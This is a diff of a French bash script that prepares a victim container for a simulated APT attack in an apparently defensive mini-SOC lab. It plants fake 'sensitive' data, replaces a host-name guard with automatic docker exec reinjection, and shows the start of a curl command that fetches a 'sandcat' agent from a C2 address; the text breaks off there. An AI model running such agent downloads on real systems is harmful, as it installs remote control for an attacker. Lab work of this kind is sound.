@@ -1,8 +1,13 @@
 #!/usr/bin/env bash
 # Préparation de la victime host4 pour le scénario APT.
-# À exécuter À L'INTÉRIEUR de host4 (comme scripts/attaque/simulate.sh) :
 #
-#   docker exec -i secres-soc-host4 bash -s < scripts/attaque/apt-victim-setup.sh
+# À lancer simplement depuis l'hôte (racine du dépôt) :
+#
+#   ./scripts/attaque/apt-victim-setup.sh
+#
+# Le script se réinjecte lui-même dans le conteneur de la victime via
+# « docker exec » ; il reste aussi compatible avec l'ancien usage
+# (docker exec -i secres-soc-host4 bash -s < scripts/attaque/apt-victim-setup.sh).
 #
 # Étapes modélisées :
 #   1. dépôt de fausses données « sensibles » (cible de l'exfiltration) ;
@@ -14,7 +19,8 @@
 set -euo pipefail
 
 # --- Configuration ---
-readonly VICTIM_HOST="host4"
+readonly VICTIM_HOST="host4"               # nom d'hôte attendu à l'intérieur du conteneur
+readonly VICTIM_CTR="secres-soc-host4"     # nom du conteneur côté hôte (préfixe-labo-noeud)
 readonly C2_SERVER="http://203.0.113.50:8888"
 readonly AGENT_GROUP="red"
 readonly DATA_DIR="/opt/donnees-sensibles"
@@ -22,10 +28,18 @@ readonly AGENT_PATH="/tmp/sandcat"
 
 refuse() { echo "REFUS : $1" >&2; exit 2; }
 
-# --- Garde-fou : uniquement sur la victime désignée ---
-name="$(uname -n)"
-[ "$name" = "$VICTIM_HOST" ] \
-    || refuse "exécution réservée à $VICTIM_HOST (machine actuelle : $name)."
+# --- Réinjection automatique dans la victime ---
+# Si l'on n'est pas déjà à l'intérieur de host4, on relance ce même script dans
+# le conteneur via docker exec. À l'intérieur, uname vaut "host4" : on saute ce
+# bloc et on exécute directement la charge utile ci-dessous.
+if [ "$(uname -n)" != "$VICTIM_HOST" ]; then
+    command -v docker >/dev/null 2>&1 \
+        || refuse "à lancer depuis l'hôte (docker requis) ou à l'intérieur de $VICTIM_HOST."
+    docker inspect "$VICTIM_CTR" >/dev/null 2>&1 \
+        || refuse "conteneur $VICTIM_CTR introuvable (le labo est-il démarré ?)."
+    echo "Hôte détecté : injection du scénario dans $VICTIM_CTR via docker exec..."
+    exec docker exec -i "$VICTIM_CTR" bash -s < "$0"
+fi
 
 echo "[1/3] Dépôt des fausses données sensibles dans $DATA_DIR"
 mkdir -p "$DATA_DIR"
@@ -42,6 +56,11 @@ EOF
 echo "ATTENTION : contenu factice destiné au labo mini-SOC." > "$DATA_DIR/LISEZMOI.txt"
 
 echo "[2/3] Récupération de l'agent depuis le C2 ($C2_SERVER)"
+# Idempotence : arrêter un agent déjà lancé (sinon le binaire reste « Text file
+# busy » et ne peut pas être réécrit), puis supprimer l'ancien binaire.
+pkill -f "$AGENT_PATH" 2>/dev/null || true
+sleep 1
+rm -f "$AGENT_PATH" 2>/dev/null || true
 # Modélise l'ouverture d'une pièce jointe de phishing qui télécharge la charge.
 curl -s -X POST \
     -H "file:sandcat.go" \
